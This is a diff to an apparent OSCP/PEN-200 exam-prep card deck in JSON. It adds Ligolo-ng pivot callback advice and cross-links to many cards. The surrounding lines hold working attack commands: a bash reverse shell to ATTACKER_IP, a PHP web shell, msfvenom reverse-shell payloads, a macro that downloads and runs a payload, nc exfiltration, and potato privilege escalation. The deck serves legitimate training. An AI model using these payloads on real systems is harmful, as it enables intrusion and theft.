@@ -5830,7 +5830,7 @@
   "env": "kali",
   "title": "MSSQL exploitation - xp_cmdshell, impersonation and hash capture (1433)",
   "objective": "Turn an MSSQL login into command execution, a shell on the Windows host, a captured NetNTLM hash, or a higher-privileged database role.",
-  "description": "Log in, check the effective SQL role, then choose the pill that matches the result. A sysadmin can test xp_cmdshell. A lower-privileged login should check impersonation and linked servers, then data and hash capture if permitted.",
+  "description": "Log in, check the effective SQL role, then choose the pill that matches the result. A sysadmin can test xp_cmdshell. A lower-privileged login should check impersonation and linked servers, then data and hash capture if permitted. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "ports": [
    "1433"
   ],
@@ -5915,6 +5915,11 @@
     "id": "v3-sa-39",
     "title": "Token & privilege abuse (Potatoes)",
     "why": "after a service-account shell with SeImpersonatePrivilege, verify the privilege escalation conditions"
+   },
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
    }
   ],
   "alternatives": [
@@ -6774,7 +6779,7 @@
   "env": "kali",
   "title": "PostgreSQL exploitation - COPY FROM PROGRAM to a shell (5432)",
   "objective": "Turn a PostgreSQL superuser login into command execution as the postgres system user.",
-  "description": "PostgreSQL has a documented feature that runs shell commands: COPY FROM PROGRAM. It needs superuser or the pg_execute_server_program role, and it is the single shortest database to foothold path on the exam.",
+  "description": "PostgreSQL has a documented feature that runs shell commands: COPY FROM PROGRAM. It needs superuser or the pg_execute_server_program role, and it is the single shortest database to foothold path on the exam. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "ports": [
    "5432"
   ],
@@ -6858,6 +6863,11 @@
     "id": "v6-svc-postgres",
     "title": "PostgreSQL enumeration (5432)",
     "why": "what this card consumes - run it first"
+   },
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
    }
   ],
   "alternatives": [
@@ -7154,7 +7164,7 @@
   "env": "kali",
   "title": "Redis exploitation - writing a key into a file that runs (6379)",
   "objective": "Turn an unauthenticated Redis into a file write, and that write into an SSH key or a webshell.",
-  "description": "Redis saves its database to a path you control. Set the path to a directory that matters, set a key to your payload, and the save writes your content to disk as the redis user.",
+  "description": "Redis saves its database to a path you control. Set the path to a directory that matters, set a key to your payload, and the save writes your content to disk as the redis user. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "ports": [
    "6379",
    "11211"
@@ -7239,6 +7249,11 @@
     "id": "v3-sa-14",
     "title": "Redis / Memcached / unusual services",
     "why": "what this card consumes - run it first"
+   },
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
    }
   ],
   "alternatives": [
@@ -7379,7 +7394,7 @@
   "env": "kali",
   "title": "Tomcat exploitation - manager to WAR to shell (8080, 8443)",
   "objective": "Turn access to the Tomcat manager application into a shell by deploying a WAR you built.",
-  "description": "Tomcat ships with default credentials often enough that the manager application is a standard OSCP foothold. Once you can reach it, deploying a WAR is code execution by design.",
+  "description": "Tomcat ships with default credentials often enough that the manager application is a standard OSCP foothold. Once you can reach it, deploying a WAR is code execution by design. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "ports": [
    "8080",
    "8443"
@@ -7450,6 +7465,11 @@
     "id": "v3-sa-14g",
     "title": "Tomcat manager (8080, 8443)",
     "why": "what this card consumes - run it first"
+   },
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
    }
   ],
   "priority": 30,
@@ -8144,7 +8164,7 @@
   "id": "v3-sa-17",
   "phase": "Standalone: Web Attacks",
   "title": "Remote File Inclusion (RFI)",
-  "description": "If the app includes remote URLs (allow_url_include=On in PHP), you can include your own malicious file. HTTP and SMB-based inclusion both work — SMB is often less filtered on Windows targets.",
+  "description": "If the app includes remote URLs (allow_url_include=On in PHP), you can include your own malicious file. HTTP and SMB-based inclusion both work — SMB is often less filtered on Windows targets. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "echo '<?php system($_GET[\"cmd\"]); ?>' > shell.php && python3 -m http.server 80",
@@ -8251,7 +8271,13 @@
   "conditional": {
    "when": "a file-inclusion parameter is already confirmed, and you want to test whether it accepts a remote URL or a UNC path rather than only local files"
   },
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
+   }
+  ]
  },
  {
   "id": "v3-sa-18",
@@ -9619,7 +9645,7 @@
   "id": "v3-web-2",
   "phase": "Standalone: Web Attacks",
   "title": "SQL injection — PostgreSQL techniques",
-  "description": "PostgreSQL supports COPY TO/FROM for file read/write and large objects for binary file handling. version() and current_database() for recon. Stacked queries often work.",
+  "description": "PostgreSQL supports COPY TO/FROM for file read/write and large objects for binary file handling. version() and current_database() for recon. Stacked queries often work. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "'; SELECT version();-- -",
@@ -9722,7 +9748,13 @@
   "conditional": {
    "when": "the injection point is backed by PostgreSQL - identified by its error text, a version() string naming PostgreSQL, or :: cast syntax being accepted"
   },
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
+   }
+  ]
  },
  {
   "id": "v3-web-3",
@@ -11303,7 +11335,7 @@
   "id": "v3-web-21",
   "phase": "Standalone: Web Attacks",
   "title": "CGI-bin / Shellshock (CVE-2014-6271)",
-  "description": "Shellshock exploits Bash via CGI scripts. If /cgi-bin/ exists and contains .sh or .cgi scripts, inject the Shellshock payload in User-Agent or other HTTP headers.",
+  "description": "Shellshock exploits Bash via CGI scripts. If /cgi-bin/ exists and contains .sh or .cgi scripts, inject the Shellshock payload in User-Agent or other HTTP headers. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "gobuster dir -u http://$IP/cgi-bin/ -w /usr/share/seclists/Discovery/Web-Content/LEGACY-SERVICES/CGIs/CGIs.txt -x sh,cgi,pl -t 30",
@@ -11393,7 +11425,13 @@
   "conditional": {
    "when": "a /cgi-bin/ directory exists and enumeration finds at least one script inside it"
   },
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
+   }
+  ]
  },
  {
   "id": "v3-web-23",
@@ -12707,7 +12745,7 @@
   "id": "v3-sa-26",
   "phase": "Standalone: Initial Access",
   "title": "Reverse shell generation & listeners",
-  "description": "Set up your listener FIRST, then trigger the reverse shell. Always try multiple payload types if one doesn't work.",
+  "description": "Set up your listener FIRST, then trigger the reverse shell. Always try multiple payload types if one doesn't work. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "sudo rlwrap nc -lvnp 443",
@@ -12843,7 +12881,13 @@
     "env": "kali"
    }
   ],
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
+   }
+  ]
  },
  {
   "id": "v3-sa-27",
@@ -13039,7 +13083,7 @@
   "id": "v3-sa-27a",
   "phase": "Standalone: Initial Access",
   "title": "Public exploit — fix it, prove RCE, then shell",
-  "description": "The PEN-200 §13.4 and §14 flow in order: copy, read, change what the author hardcoded, watch it in Burp if it talks HTTP, compile for the right platform, dry-run, prove execution with the cheapest thing that works, and only then a reverse shell.",
+  "description": "The PEN-200 §13.4 and §14 flow in order: copy, read, change what the author hardcoded, watch it in Burp if it talks HTTP, compile for the right platform, dry-run, prove execution with the cheapest thing that works, and only then a reverse shell. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "searchsploit -m '<EXPLOIT_ID>'",
@@ -13164,6 +13208,11 @@
     "id": "v3-sa-26",
     "title": "Reverse shell generation & listeners",
     "why": "the payload once RCE is proven"
+   },
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
    }
   ]
  },
@@ -14855,7 +14904,7 @@
   "id": "v3-sa-36a",
   "phase": "Standalone: Linux Privilege Escalation",
   "title": "Wildcard injection (cron + tar/rsync)",
-  "description": "If a cron job runs tar or rsync with a * wildcard in a directory you can write to, create filenames that tar/rsync interprets as command-line flags.",
+  "description": "If a cron job runs tar or rsync with a * wildcard in a directory you can write to, create filenames that tar/rsync interprets as command-line flags. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "echo 'bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1' > /path/rev.sh && chmod +x /path/rev.sh",
@@ -14951,6 +15000,11 @@
     "id": "v3-lpe-5",
     "title": "Cron wildcard injection — deep exploitation",
     "why": "the SUID-bash payload and a verification step, for when you cannot hold a listener open — check /tmp is not nosuid first"
+   },
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
    }
   ]
  },
@@ -16166,7 +16220,7 @@
   "id": "v3-lpe-11",
   "phase": "Standalone: Linux Privilege Escalation",
   "title": "Logrotate exploitation (logrotten)",
-  "description": "If logrotate processes a log file you can write to, the logrotten exploit can race the rotation to write an arbitrary file as root. Requires logrotate running as root with 'create' directive.",
+  "description": "If logrotate processes a log file you can write to, the logrotten exploit can race the rotation to write an arbitrary file as root. Requires logrotate running as root with 'create' directive. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "cat /etc/logrotate.conf && ls /etc/logrotate.d/",
@@ -16252,7 +16306,13 @@
    "when": "logrotate runs as root on this target AND its configuration covers a log file or directory you can write to - check the config before anything else on this card"
   },
   "install": "logrotten is not packaged in Kali. Get logrotten.c from its Exploit-DB entry or GitHub, serve it from your Kali web server, and compile it on the target where possible so it matches that system's libc.",
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
+   }
+  ]
  },
  {
   "id": "v3-lpe-12",
@@ -17353,7 +17413,7 @@
   "id": "v3-sa-39",
   "phase": "Standalone: Windows Privilege Escalation",
   "title": "Token & privilege abuse (Potatoes)",
-  "description": "SeImpersonatePrivilege in whoami /priv is the single most common Windows escalation on the exam. Four moves, in order: serve the binaries and start a listener on Kali, pull the potato and nc.exe to the box, run the potato with nc.exe as the payload, catch SYSTEM.",
+  "description": "SeImpersonatePrivilege in whoami /priv is the single most common Windows escalation on the exam. Four moves, in order: serve the binaries and start a listener on Kali, pull the potato and nc.exe to the box, run the potato with nc.exe as the payload, catch SYSTEM. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "whoami /priv",
@@ -17808,7 +17868,13 @@
   ],
   "install": "PrintSpoofer64.exe (itm4n v1.0) and GodPotato-NET4.exe (BeichenDream v1.20) are in ~/evil on this Kali alongside nc.exe, so serving ~/evil covers the whole card offline. SweetPotato and JuicyPotatoNG are not staged - the two above cover every build on the exam.",
   "workflow": true,
-  "seeAlso": null,
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
+   }
+  ],
   "pickerLabel": "I am on the box via",
   "pickerAll": "show all",
   "priority": 5
@@ -19337,7 +19403,7 @@
   "id": "v3-wpe-10",
   "phase": "Standalone: Windows Privilege Escalation",
   "title": "Unquoted service path exploitation (detailed)",
-  "description": "If a service has a path like C:\\Program Files\\Vuln Service\\app.exe (no quotes, spaces in path), Windows checks C:\\Program.exe, C:\\Program Files\\Vuln.exe first. Place your binary in the checked path.",
+  "description": "If a service has a path like C:\\Program Files\\Vuln Service\\app.exe (no quotes, spaces in path), Windows checks C:\\Program.exe, C:\\Program Files\\Vuln.exe first. Place your binary in the checked path. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "wmic service get name,displayname,pathname,startmode | findstr /i \"auto\" | findstr /i /v \"c:\\windows\"",
@@ -19431,7 +19497,13 @@
   "conditional": {
    "when": "a service has an unquoted path containing spaces AND you can write to an intermediate directory on that path AND you can restart the service"
   },
-  "seeAlso": null,
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
+   }
+  ],
   "priority": 13
  },
  {
@@ -20534,7 +20606,7 @@
   "id": "v3-sa-postlinux",
   "phase": "Standalone: Linux Post-Exploitation",
   "title": "Root on this host — proof, dump, loot, spray",
-  "description": "Pick how you are root here - SSH creds from Kali, a user shell with sudo, or a root shell already - then flag first, every credential store, what the host reaches, and spray it all before the next box.",
+  "description": "Pick how you are root here - SSH creds from Kali, a user shell with sudo, or a root shell already - then flag first, every credential store, what the host reaches, and spray it all before the next box. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "ssh '<USER>'@$IP",
@@ -20756,6 +20828,11 @@
    {
     "id": "v8-ref-openbox",
     "label": "admin now? open the box: own user, firewall off, RDP / WinRM / SSH on"
+   },
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
    }
   ],
   "pickerLabel": "I am root here with",
@@ -26134,7 +26211,7 @@
   "id": "v3-ref-0",
   "phase": "Reference: File Transfers",
   "title": "Linux file transfers",
-  "description": "Methods for transferring tools to Linux targets. Python HTTP server is the go-to. Always have multiple methods ready.",
+  "description": "Methods for transferring tools to Linux targets. Python HTTP server is the go-to. Always have multiple methods ready. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "python3 -m http.server 8081",
@@ -26217,6 +26294,11 @@
    {
     "id": "v4-tool-markkit",
     "label": "mark* toolkit"
+   },
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
    }
   ]
  },
@@ -26386,7 +26468,7 @@
   "id": "v3-ref-1b",
   "phase": "Reference: File Transfers",
   "title": "Exfiltration techniques",
-  "description": "Getting data OUT of the target when outbound connections are restricted.",
+  "description": "Getting data OUT of the target when outbound connections are restricted. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "nc -lvnp 9001 > loot.txt",
@@ -26449,13 +26531,19 @@
     "note": "Reading /etc/shadow needs root, and pasted base64 corrupts easily if anything wraps the lines."
    }
   ],
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
+   }
+  ]
  },
  {
   "id": "v3-ref-2",
   "phase": "Reference: Shells & Payloads",
   "title": "Reverse shell one-liners",
-  "description": "Quick reference for reverse shells in different languages. Set up listener FIRST.",
+  "description": "Quick reference for reverse shells in different languages. Set up listener FIRST. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "bash -i >& /dev/tcp/ATTACKER_IP/443 0>&1",
@@ -26570,6 +26658,11 @@
    {
     "id": "v3-sa-19",
     "label": "getting the web shell there (File upload attacks)"
+   },
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
    }
   ]
  },
@@ -26944,7 +27037,7 @@
   "id": "v3-shell-0",
   "phase": "Reference: Shells & Payloads",
   "title": "msfvenom payload generation reference",
-  "description": "msfvenom generates payloads for all platforms — it is FULLY ALLOWED, unlimited use. Only catching shells with multi/handler (msfconsole) counts as your ONE Metasploit use. Catch msfvenom payloads with nc instead to save your Metasploit attempt. Staged (/) = smaller, needs multi/handler. Stageless (_) = self-contained, works with nc.",
+  "description": "msfvenom generates payloads for all platforms — it is FULLY ALLOWED, unlimited use. Only catching shells with multi/handler (msfconsole) counts as your ONE Metasploit use. Catch msfvenom payloads with nc instead to save your Metasploit attempt. Staged (/) = smaller, needs multi/handler. Stageless (_) = self-contained, works with nc. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o rev.exe",
@@ -27075,7 +27168,13 @@
     "explanation": "List the encoders"
    }
   ],
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
+   }
+  ]
  },
  {
   "id": "v3-shell-1",
@@ -27145,7 +27244,7 @@
   "id": "v3-shell-2",
   "phase": "Reference: Shells & Payloads",
   "title": "Windows reverse shells without PowerShell",
-  "description": "When PowerShell is blocked or monitored, use native Windows binaries to get a shell. LOLBAS techniques + pre-compiled binaries.",
+  "description": "When PowerShell is blocked or monitored, use native Windows binaries to get a shell. LOLBAS techniques + pre-compiled binaries. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "",
@@ -27333,7 +27432,13 @@
     "explanation": "Run it - separate line, no && (PowerShell rejects &)"
    }
   ],
-  "seeAlso": null,
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
+   }
+  ],
   "workflow": true,
   "pickerLabel": "I am on the box via",
   "pickerAll": "show all",
@@ -27688,8 +27793,31 @@
    },
    {
     "cmd": "listener_add --addr 0.0.0.0:4444 --to 127.0.0.1:4444 --tcp",
-    "section": "VERIFY",
-    "explanation": "Catch reverse shells from internal hosts: point them at the pivot's internal IP on 4444 and it relays to your Kali listener"
+    "section": "CALLBACK THROUGH THE PIVOT",
+    "explanation": "In the Ligolo proxy, select the agent on the target network first. This listens on that pivot host and forwards connections to Kali port 4444."
+   },
+   {
+    "cmd": "listener_list",
+    "section": "CALLBACK THROUGH THE PIVOT",
+    "explanation": "In the Ligolo proxy, confirm the listener is attached to the selected agent. Find the pivot host IP on the target network with ipconfig or ip addr on that host."
+   },
+   {
+    "cmd": "powershell -NoProfile -Command \"Test-NetConnection PIVOT_INTERNAL_IP -Port 4444 -InformationLevel Quiet\"",
+    "env": "windows",
+    "section": "CALLBACK THROUGH THE PIVOT",
+    "explanation": "On a Windows target, test its route to the pivot host IP and listener port. True means TCP reached the Ligolo listener. The test opens a connection, so start or restart a one-shot Kali nc listener after this test."
+   },
+   {
+    "cmd": "",
+    "step": true,
+    "section": "CALLBACK THROUGH THE PIVOT",
+    "explanation": "Use the pivot host’s internal IP as the callback address in the target command or LHOST payload. A routed Kali-to-target connection does not establish a target-to-Kali return route. If you test the listener with a TCP connection, restart a one-shot nc listener afterward."
+   },
+   {
+    "cmd": "rlwrap nc -lvnp 4444",
+    "env": "kali",
+    "section": "CALLBACK THROUGH THE PIVOT",
+    "explanation": "On Kali, start this after any port test. Leave it listening, then trigger the target callback to PIVOT_INTERNAL_IP:4444. The Ligolo relay reaches this local listener."
    },
    {
     "cmd": "listener_add --addr 0.0.0.0:8000 --to 127.0.0.1:80 --tcp",
@@ -31631,7 +31759,7 @@
   "id": "v3-ref-6",
   "phase": "Reference: Metasploit (1 Machine Only)",
   "title": "⚠️ Metasploit Framework — RESTRICTED",
-  "description": "You may use Metasploit/Meterpreter on exactly ONE target machine. Choose wisely — save it for a machine you can't crack manually. Once used, every MSF action counts against that machine. multi/handler with msfvenom payload = Metasploit use.",
+  "description": "You may use Metasploit/Meterpreter on exactly ONE target machine. Choose wisely — save it for a machine you can't crack manually. Once used, every MSF action counts against that machine. multi/handler with msfvenom payload = Metasploit use. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "msfconsole -q",
@@ -31695,7 +31823,13 @@
     "note": "Unambiguously the restricted use. From here on, this machine is the one machine, under any reading of the rule."
    }
   ],
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
+   }
+  ]
  },
  {
   "id": "v3-ref-7",
@@ -32954,7 +33088,7 @@
   "kind": "reference",
   "env": "kali",
   "title": "msfvenom",
-  "description": "Payload generation only - this does not count as Metasploit use on the exam. Reverse shells as exe, elf, war, dll and raw shellcode for a public exploit.",
+  "description": "Payload generation only - this does not count as Metasploit use on the exam. Reverse shells as exe, elf, war, dll and raw shellcode for a public exploit. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "objective": "Know this tool's flags well enough to use it without reading the help on the day: the manual below is its own --help, captured on this Kali; the commands are the ones that come up on the exam.",
   "manual": "MsfVenom - a Metasploit standalone payload generator.\nAlso a replacement for msfpayload and msfencode.\nUsage: /usr/bin/msfvenom [options] <var=val>\nExample: /usr/bin/msfvenom -p windows/meterpreter/reverse_tcp LHOST=<IP> -f exe -o payload.exe\n\nOptions:\n    -l, --list            <type>     List all modules for [type]. Types are: payloads, encoders, nops, platforms, archs, encrypt, formats, all\n    -p, --payload         <payload>  Payload to use (--list payloads to list, --list-options for arguments). Specify '-' or STDIN for custom\n        --list-options               List --payload <value>'s standard, advanced and evasion options\n    -f, --format          <format>   Output format (use --list formats to list)\n    -e, --encoder         <encoder>  The encoder to use (use --list encoders to list)\n        --service-name    <value>    The service name to use when generating a service binary\n        --sec-name        <value>    The new section name to use when generating large Windows binaries. Default: random 4-character alpha string\n        --smallest                   Generate the smallest possible payload using all available encoders\n        --encrypt         <value>    The type of encryption or encoding to apply to the shellcode (use --list encrypt to list)\n        --encrypt-key     <value>    A key to be used for --encrypt\n        --encrypt-iv      <value>    An initialization vector for --encrypt\n    -a, --arch            <arch>     The architecture to use for --payload and --encoders (use --list archs to list)\n        --platform        <platform> The platform for --payload (use --list platforms to list)\n    -o, --out             <path>     Save the payload to a file\n    -b, --bad-chars       <list>     Characters to avoid example: '\\x00\\xff'\n    -n, --nopsled         <length>   Prepend a nopsled of [length] size on to the payload\n        --pad-nops                   Use nopsled size specified by -n <length> as the total payload size, auto-prepending a nopsled of quantity (nops minus payload length)\n    -s, --space           <length>   The maximum size of the resulting payload\n        --encoder-space   <length>   The maximum size of the encoded payload (defaults to the -s value)\n    -i, --iterations      <count>    The number of times to encode the payload\n    -c, --add-code        <path>     Specify an additional win32 shellcode file to include\n    -x, --template        <path>     Specify a custom executable file to use as a template\n    -k, --keep                       Preserve the --template behaviour and inject the payload as a new thread\n    -v, --var-name        <value>    Specify a custom variable name to use for certain output formats\n    -t, --timeout         <second>   The number of seconds to wait when reading the payload from STDIN (default 30, 0 to disable)\n        --refresh-cache              Rebuild the module metadata cache from disk before listing\n    -h, --help                       Show this message",
   "commands": [
@@ -33007,7 +33141,13 @@
     "when": "A flag here fails against the real target - check the manual section above, note the fix on the card, and come back."
    }
   ],
-  "seeAlso": [],
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
+   }
+  ],
   "links": [],
   "tools": [],
   "mine": false
@@ -33560,7 +33700,7 @@
   "id": "v3-ref-phish-office",
   "phase": "Reference: Client-Side Attacks",
   "title": "Office macro payloads (VBA)",
-  "description": "VBA macros in Word/Excel are a core PEN-200 client-side vector. The simulated user opens the document and clicks 'Enable Content'. Your macro downloads and executes a payload.",
+  "description": "VBA macros in Word/Excel are a core PEN-200 client-side vector. The simulated user opens the document and clicks 'Enable Content'. Your macro downloads and executes a payload. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f exe -o payload.exe",
@@ -33618,13 +33758,19 @@
   "conditional": {
    "when": "the target explicitly presents a client-side scenario - a mail service in scope, a stated or discovered user who opens attachments, and no other way in"
   },
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
+   }
+  ]
  },
  {
   "id": "v3-ref-phish-hta",
   "phase": "Reference: Client-Side Attacks",
   "title": "HTA payloads (mshta.exe)",
-  "description": "HTML Applications (.hta) execute via mshta.exe — built into Windows. The user clicks a link or opens the file, and your embedded VBScript/JScript runs with full privileges. No Office needed.",
+  "description": "HTML Applications (.hta) execute via mshta.exe — built into Windows. The user clicks a link or opens the file, and your embedded VBScript/JScript runs with full privileges. No Office needed. For a callback through Ligolo, replace the displayed Attacker IP with the pivot host’s IP on the target network. Set a Ligolo listener on that agent for the same port and start the Kali listener after any connectivity test. The Ligolo pivot card has the full sequence.",
   "commands": [
    {
     "cmd": "msfvenom -p windows/x64/shell_reverse_tcp LHOST=ATTACKER_IP LPORT=443 -f hta-psh -o evil.hta",
@@ -33672,7 +33818,13 @@
   "conditional": {
    "when": "the target explicitly presents a client-side scenario and you have a way to put a link or file in front of a user"
   },
-  "seeAlso": null
+  "seeAlso": [
+   {
+    "id": "v3-pivot-0",
+    "title": "Ligolo-ng — the pivot to reach for first",
+    "why": "set up the return path for a callback from an internal target"
+   }
+  ]
  },
  {
   "id": "v3-ref-phish-lnk",
